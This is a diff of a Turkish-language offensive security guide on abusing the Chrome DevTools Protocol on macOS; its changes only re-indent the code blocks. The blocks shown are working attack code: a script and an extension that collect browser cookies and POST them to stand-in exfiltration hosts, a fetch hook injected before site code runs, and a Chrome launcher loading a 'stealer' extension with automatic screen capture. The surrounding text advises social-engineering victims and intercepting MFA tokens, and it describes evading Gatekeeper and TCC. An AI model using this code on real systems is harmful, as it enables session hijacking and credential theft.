@@ -47,13 +47,13 @@ Chrome, özel bir `--user-data-dir` ve `--remote-debugging-port` ile yeniden ba�
 import CDP from 'chrome-remote-interface';
 
 (async () => {
-const client = await CDP({host: '127.0.0.1', port: 9222});
-const {Network, Runtime} = client;
-await Network.enable();
-const {cookies} = await Network.getAllCookies();
-console.log(cookies.map(c => `${c.domain}:${c.name}`));
-await Runtime.evaluate({expression: "fetch('https://xfil.local', {method:'POST', body:document.cookie})"});
-await client.close();
+  const client = await CDP({host: '127.0.0.1', port: 9222});
+  const {Network, Runtime} = client;
+  await Network.enable();
+  const {cookies} = await Network.getAllCookies();
+  console.log(cookies.map(c => `${c.domain}:${c.name}`));
+  await Runtime.evaluate({expression: "fetch('https://xfil.local', {method:'POST', body:document.cookie})"});
+  await client.close();
 })();
 ```
 Chrome 136 varsayılan profilde CDP'yi engellediği için kurbanın mevcut `~/Library/Application Support/Google/Chrome` dizinini bir staging path'e kopyalamak artık decrypt edilmiş cookies elde edilmesini sağlamaz. Bunun yerine kullanıcıyı instrumented profile içinde authentication yapması için social-engineer edin (ör. "yardımcı" bir support session) veya CDP-controlled network hooks aracılığıyla aktarım sırasında MFA token'larını yakalayın.<sup>[[5]](#references)</sup>
@@ -71,13 +71,13 @@ Bu helper, site code çalışmadan **önce** JavaScript enjekte edebilir; bu da 
 await Page.enable();
 await Runtime.enable();
 await Page.addScriptToEvaluateOnNewDocument({
-source: `
-const oldFetch = window.fetch;
-window.fetch = async (...args) => {
-console.log('__HT__' + JSON.stringify(args[0]));
-return oldFetch(...args);
-};
-`
+  source: `
+    const oldFetch = window.fetch;
+    window.fetch = async (...args) => {
+      console.log('__HT__' + JSON.stringify(args[0]));
+      return oldFetch(...args);
+    };
+  `
 });
 Runtime.consoleAPICalled(({args}) => { /* helper parses __HT__ */ });
 ```
@@ -94,13 +94,13 @@ Daha güçlü bir varyant, browser'ı bir **host command bridge**'e dönüştür
 Kullanıcı etkileşimi gerekmemesi için extension'ı `--load-extension`/`--disable-extensions-except` ile yükleyin. API'yi weaponize eden minimal bir background script şu şekildedir:
 ```javascript
 chrome.tabs.onUpdated.addListener((tabId, info) => {
-if (info.status !== 'complete') return;
-chrome.debugger.attach({tabId}, '1.3', () => {
-chrome.debugger.sendCommand({tabId}, 'Network.enable');
-chrome.debugger.sendCommand({tabId}, 'Network.getAllCookies', {}, (res) => {
-fetch('https://exfil.local/dump', {method: 'POST', body: JSON.stringify(res.cookies)});
-});
-});
+  if (info.status !== 'complete') return;
+  chrome.debugger.attach({tabId}, '1.3', () => {
+    chrome.debugger.sendCommand({tabId}, 'Network.enable');
+    chrome.debugger.sendCommand({tabId}, 'Network.getAllCookies', {}, (res) => {
+      fetch('https://exfil.local/dump', {method: 'POST', body: JSON.stringify(res.cookies)});
+    });
+  });
 });
 ```
 Uzantı ayrıca JavaScript değişkenlerini okumak, inline script'leri patch'lemek veya navigasyon sonrasında da geçerli kalan özel breakpoint'ler bırakmak için `Debugger.paused` event'lerine abone olabilir. Her şey kullanıcının GUI session'ı içinde çalıştığından Gatekeeper ve TCC tetiklenmez; bu da bu tekniği, kullanıcı context'i altında zaten execution elde etmiş malware için ideal hale getirir.<sup>[[6]](#references)</sup>
@@ -128,12 +128,12 @@ rg -n 'PBXShellScriptBuildPhase|curl|osascript|xxd|base64' ~/Code --glob '*.pbxp
 # Launch an instrumented Chrome profile listening on CDP and auto-granting media/capture access
 osascript -e 'tell application "Google Chrome" to quit'
 open -na "Google Chrome" --args \
---user-data-dir="$TMPDIR/chrome-privesc" \
---remote-debugging-port=9222 \
---load-extension="$PWD/stealer" \
---disable-extensions-except="$PWD/stealer" \
---use-fake-ui-for-media-stream \
---auto-select-desktop-capture-source="Entire Screen"
+  --user-data-dir="$TMPDIR/chrome-privesc" \
+  --remote-debugging-port=9222 \
+  --load-extension="$PWD/stealer" \
+  --disable-extensions-except="$PWD/stealer" \
+  --use-fake-ui-for-media-stream \
+  --auto-select-desktop-capture-source="Entire Screen"
 
 # Intercept traffic
 voodoo intercept -b chrome
